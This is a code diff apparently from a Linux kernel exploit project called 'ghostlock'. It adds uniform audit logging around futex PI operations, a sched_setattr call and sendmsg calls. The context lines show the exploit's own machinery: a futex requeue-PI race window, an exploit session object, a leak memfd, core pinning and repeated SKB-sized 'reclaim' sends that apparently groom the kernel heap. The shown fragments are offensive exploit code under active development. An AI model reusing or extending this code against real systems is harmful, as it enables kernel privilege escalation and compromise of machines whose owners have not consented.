@@ -162,6 +162,18 @@ namespace ghostlock::support {
         return;
     }
 
+    namespace {
+        /* pass6.3 R2: shared enter/post tag so reconstruction is mechanical. */
+        const char *futex_cmd_tag(int32_t cmd) noexcept {
+            switch (cmd) {
+                case FUTEX_LOCK_PI: return "futex_lock_pi";
+                case FUTEX_UNLOCK_PI: return "futex_unlock_pi";
+                case FUTEX_CMP_REQUEUE_PI: return "futex_cmp_requeue_pi";
+                default: return "futex_other";
+            }
+        }
+    } // namespace
+
     long futex_op(uint32_t *uaddr, int32_t op, uint32_t val,
                   const void *timeout_or_value, uint32_t *uaddr2,
                   uint32_t val3) {
@@ -172,15 +184,17 @@ namespace ghostlock::support {
          * deliberately NOT audited here: an O_SYNC write between
          * waiter_waiting.store(1) and the futex entry would shift the requeue
          * race window. errno is preserved around both lines so caller-visible
-         * semantics are byte-identical. */
+         * semantics are byte-identical. pass6.3 R2: enter and post share the
+         * tag= key and the post line is the uniform SYSPOST form. */
         const int32_t cmd = op & FUTEX_CMD_MASK;
         const bool audit = cmd == FUTEX_LOCK_PI || cmd == FUTEX_UNLOCK_PI ||
                            cmd == FUTEX_CMP_REQUEUE_PI;
+        const char *tag = futex_cmd_tag(cmd);
         if (audit) {
             const int saved = errno;
-            pr_info("FUTEXOP enter cmd=%d uaddr=%p val=%u uaddr2=%p val3=%u "
-                    "t=%lldus\n",
-                    cmd, static_cast<void *>(uaddr), val,
+            pr_info("FUTEXOP enter tag=%s cmd=%d uaddr=%p val=%u uaddr2=%p "
+                    "val3=%u t=%lldus\n",
+                    tag, cmd, static_cast<void *>(uaddr), val,
                     static_cast<void *>(uaddr2), val3, trial_now_us());
             errno = saved;
         }
@@ -188,9 +202,8 @@ namespace ghostlock::support {
                 syscall(SYS_futex, uaddr, op, val, timeout_or_value, uaddr2, val3);
         if (audit) {
             const int saved = errno;
-            pr_info("FUTEXOP leave cmd=%d ret=%ld errno=%d word=%u t=%lldus\n",
-                    cmd, ret, saved, uaddr != nullptr ? *uaddr : 0u,
-                    trial_now_us());
+            pr_info("SYSPOST tag=%s ret=%ld errno=%d word=%u t=%lldus\n", tag,
+                    ret, saved, uaddr != nullptr ? *uaddr : 0u, trial_now_us());
             errno = saved;
         }
         return ret;
@@ -204,6 +217,14 @@ namespace ghostlock::support {
         attr.sched_nice = nice_value;
         errno = 0;
         long ret = syscall(274, tid, &attr, 0);
+        /* pass6.3 R2: uniform post-call audit (the enter banner is the
+         * consumer's trigger_diag, tag=sched_setattr). errno preserved. */
+        {
+            const int saved = errno;
+            pr_info("SYSPOST tag=sched_setattr ret=%ld errno=%d t=%lldus\n",
+                    ret, saved, trial_now_us());
+            errno = saved;
+        }
         if (ret != 0) {
             pr_error("sched_setattr(%d,BATCH,nice=%d) ret=%ld errno=%d\n", tid, nice_value, ret, errno);
         }
@@ -714,12 +735,17 @@ namespace ghostlock::support {
         msg.msg_iov = &iov;
         msg.msg_iovlen = 1;
 
-        /* pass6.2: sendmsg audit (owner addendum item 2) - PCP shaping send.
-         * SYSCHK aborts with its own persisted error line on failure. */
-        pr_info("SENDMSG enter kind=pcp len=%zu t=%lldus\n",
+        /* pass6.2/6.3 R2: sendmsg audit - PCP shaping send; SYSCHK aborts with
+         * its own persisted error line on failure. */
+        pr_info("SENDMSG enter tag=sendmsg_pcp kind=pcp len=%zu t=%lldus\n",
                 (size_t) kernel::SKB_SEND_SIZE, trial_now_us());
-        SYSCHK(sendmsg(pcp_shaping_sv[0], &msg, 0));
-        pr_info("SENDMSG leave kind=pcp ret=ok t=%lldus\n", trial_now_us());
+        const ssize_t pcp_sent = SYSCHK(sendmsg(pcp_shaping_sv[0], &msg, 0));
+        {
+            const int saved = errno;
+            pr_info("SYSPOST tag=sendmsg_pcp ret=%zd errno=%d t=%lldus\n",
+                    pcp_sent, saved, trial_now_us());
+            errno = saved;
+        }
 
         kernel::pin_to_core(static_cast<size_t>(config::runtime_config_snapshot().main_cpu));
         sched_yield();
@@ -754,13 +780,19 @@ namespace ghostlock::support {
         }
         session::g_exploit_session.heap.leak_memfd.reset();
         for (int32_t i = 0; i < kernel::SKB_RECLAIM_SENDS; i++) {
-            /* pass6.2: sendmsg audit (owner addendum item 2) - reclaim sends. */
-            pr_info("SENDMSG enter kind=reclaim idx=%d len=%zu t=%lldus\n", i,
-                    (size_t) kernel::SKB_SEND_SIZE, trial_now_us());
+            /* pass6.2/6.3 R2: sendmsg audit - reclaim sends. */
+            pr_info("SENDMSG enter tag=sendmsg_reclaim kind=reclaim idx=%d "
+                    "len=%zu t=%lldus\n",
+                    i, (size_t) kernel::SKB_SEND_SIZE, trial_now_us());
             errno = 0;
             ssize_t sent = sendmsg(reclaim_sv[0], &msg, MSG_DONTWAIT);
-            pr_info("SENDMSG leave kind=reclaim idx=%d ret=%zd errno=%d t=%lldus\n",
-                    i, sent, errno, trial_now_us());
+            {
+                const int saved = errno;
+                pr_info("SYSPOST tag=sendmsg_reclaim idx=%d ret=%zd errno=%d "
+                        "t=%lldus\n",
+                        i, sent, saved, trial_now_us());
+                errno = saved;
+            }
             if (sent <= 0) {
                 break;
             }
